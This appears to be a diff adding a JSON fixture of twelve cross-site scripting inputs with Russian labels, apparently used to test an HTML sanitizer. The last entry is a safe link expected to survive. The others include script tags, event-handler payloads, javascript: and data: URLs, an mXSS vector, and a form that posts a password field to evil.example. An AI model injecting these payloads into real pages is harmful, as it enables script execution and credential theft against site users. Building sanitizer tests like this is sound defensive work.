@@ -1,0 +1,62 @@
+[
+  {
+    "id": "s1",
+    "name": "Тег script",
+    "payload": "<script>alert('XSS')</script>Привет"
+  },
+  {
+    "id": "s2",
+    "name": "img onerror",
+    "payload": "<img src=x onerror=alert(1)>"
+  },
+  {
+    "id": "s3",
+    "name": "svg onload",
+    "payload": "<svg onload=alert(1)><circle r=5></svg>"
+  },
+  {
+    "id": "s4",
+    "name": "javascript: в ссылке",
+    "payload": "<a href=\"javascript:alert(1)\">нажми</a>"
+  },
+  {
+    "id": "s5",
+    "name": "javascript: с кодировкой",
+    "payload": "<a href=\"jav&#x09;ascript:alert(1)\">нажми</a>"
+  },
+  {
+    "id": "s6",
+    "name": "data: URL",
+    "payload": "<a href=\"data:text/html,<script>alert(1)</script>\">нажми</a>"
+  },
+  {
+    "id": "s7",
+    "name": "Атрибут без кавычек",
+    "payload": "<b onmouseover=alert(1) x=y>наведи</b>"
+  },
+  {
+    "id": "s8",
+    "name": "iframe",
+    "payload": "<iframe src=\"https://evil.example\"></iframe>"
+  },
+  {
+    "id": "s9",
+    "name": "style с url()",
+    "payload": "<p style=\"background:url(javascript:alert(1))\">текст</p>"
+  },
+  {
+    "id": "s10",
+    "name": "form + input",
+    "payload": "<form action=\"https://evil.example\"><input name=password></form>"
+  },
+  {
+    "id": "s11",
+    "name": "Незакрытые теги (mXSS)",
+    "payload": "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>"
+  },
+  {
+    "id": "s12",
+    "name": "Безопасная ссылка (должна остаться)",
+    "payload": "<a href=\"https://example.com\">пример</a> и <b>жирный</b>"
+  }
+]
